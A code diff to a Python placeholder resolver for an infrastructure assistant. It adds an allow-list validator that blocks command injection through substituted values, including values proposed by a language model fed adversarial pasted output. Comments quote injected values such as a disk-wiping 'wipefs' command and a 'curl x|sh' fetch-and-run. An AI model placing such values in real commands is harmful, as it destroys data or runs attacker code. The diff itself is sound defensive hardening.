@@ -11,6 +11,7 @@ from __future__ import annotations
 
 from typing import Optional
 
+import ipaddress
 import json
 import logging
 import re
@@ -31,6 +32,50 @@ _PLACEHOLDER_TOKEN_RE = re.compile(r"<([A-Z][A-Z0-9_\-]{1,48})>")
 # model (fed adversarial pasted output) can't inject e.g. `local-lvm; wipefs -a
 # /dev/sda`. Also excludes the pre-existing `<` (nested token) and newline bars.
 _UNSAFE_RESOLVER_VALUE_RE = re.compile(r"[;&|$`<>\n\r]")
+_MAX_PLACEHOLDER_VALUE = 200
+_HOSTNAME_RE = re.compile(r"^(?=.{1,253}$)[A-Za-z0-9](?:[A-Za-z0-9-]{0,61}[A-Za-z0-9])?(?:\.[A-Za-z0-9](?:[A-Za-z0-9-]{0,61}[A-Za-z0-9])?)*\.?$")
+
+
+def _token_kind(token: str) -> str:
+    """§17.2528 — what shape a placeholder's value must have, read from its NAME."""
+    t = (token or "").upper().replace("-", "_")
+    parts = t.split("_")
+    if any(p in ("VMID", "CTID", "VMIDS") for p in parts) or t in ("ID", "VM_ID", "CT_ID", "GUEST_ID"):
+        return "vmid"
+    if "PORT" in parts:
+        return "port"
+    if any(p in ("IP", "IPV4", "IPV6", "ADDR", "ADDRESS") for p in parts):
+        return "ip"
+    if any(p in ("HOST", "HOSTNAME", "FQDN") for p in parts):
+        return "host"
+    return "generic"
+
+
+def safe_placeholder_value(token: str, value) -> Optional[str]:
+    """§17.2528 — the ONE check every substitution passes (operator pins, this node's learned pins, the
+    model resolver, values learned from a paste): the value as it may enter a command block, or None
+    to refuse it. A token whose kind is known by its name gets an ALLOW-list shape (VMID/CTID digits,
+    PORT 1-65535, IP via ipaddress, HOST a hostname or an address); anything else is refused on a shell
+    metacharacter or over 200 chars. §17.854 C3 guarded only the model resolver, so a value read out of
+    pasted output (`106; curl x|sh`) or pinned in Layer 1 went into the copy-paste block verbatim."""
+    v = str(value if value is not None else "").strip()
+    if not v or len(v) > _MAX_PLACEHOLDER_VALUE or _UNSAFE_RESOLVER_VALUE_RE.search(v):
+        return None
+    kind = _token_kind(token)
+    if kind == "vmid":
+        return v if re.fullmatch(r"\d{2,9}", v) else None
+    if kind == "port":
+        return v if re.fullmatch(r"\d{1,5}", v) and 1 <= int(v) <= 65535 else None
+    if kind in ("ip", "host"):
+        try:
+            ipaddress.ip_address(v.split("/", 1)[0] if kind == "ip" else v)
+            return v
+        except ValueError:
+            pass
+        if kind == "ip":
+            return None
+        return v if _HOSTNAME_RE.match(v) else None
+    return v
 
 
 _PLACEHOLDER_RESOLVER_TOOL = model_router.Tool(
@@ -134,6 +179,14 @@ async def resolve_placeholders(
                 for k, v in ((env.get("substitutions_by_node") or {}).get(node_key) or {}).items()
                 if str(v).strip()
             }
+        # §17.2528 — Layer 1 values pass the same check as every other source; a refused one is dropped
+        # (the token then goes to the model layer or stays a visible <PLACEHOLDER>), never substituted.
+        for _scope, _vals in (("operator", subs), ("learned", node_subs)):
+            for _k in list(_vals):
+                if safe_placeholder_value(_k, _vals[_k]) is None:
+                    logger.warning("assist_placeholder_value_refused scope=%s token=%s value=%r",
+                                   _scope, _k, _vals[_k][:60])
+                    _vals.pop(_k)
         applied: dict = {}
         out = text
         # Layer 1 — deterministic: pinned values win, no model involved.
@@ -176,8 +229,7 @@ async def resolve_placeholders(
                     val = str(r.get("value") or "").strip()
                     kind = r.get("kind")
                     if (tok in tokens and kind in ("known", "suggested") and val
-                            and len(val) <= 200
-                            and not _UNSAFE_RESOLVER_VALUE_RE.search(val)):
+                            and safe_placeholder_value(tok, val) is not None):   # §17.2528
                         # §17.1015 — ENFORCE the system prompt's own rule:
                         # "Never invent a kind=known value that is not literally
                         # supported by the facts." It was a request, and the
@@ -320,7 +372,9 @@ async def extract_substitutions(
     out: dict[str, str] = {}
     for k, v in raw.items():
         key = str(k).strip().strip("<>")
-        val = str(v).strip()
+        val = safe_placeholder_value(key, v)    # §17.2528 — pasted output is not trusted to be a value
         if key in allowed and val:
             out[key] = val
+        elif key in allowed and str(v).strip():
+            logger.warning("assist_learned_value_refused token=%s value=%r", key, str(v)[:60])
     return out
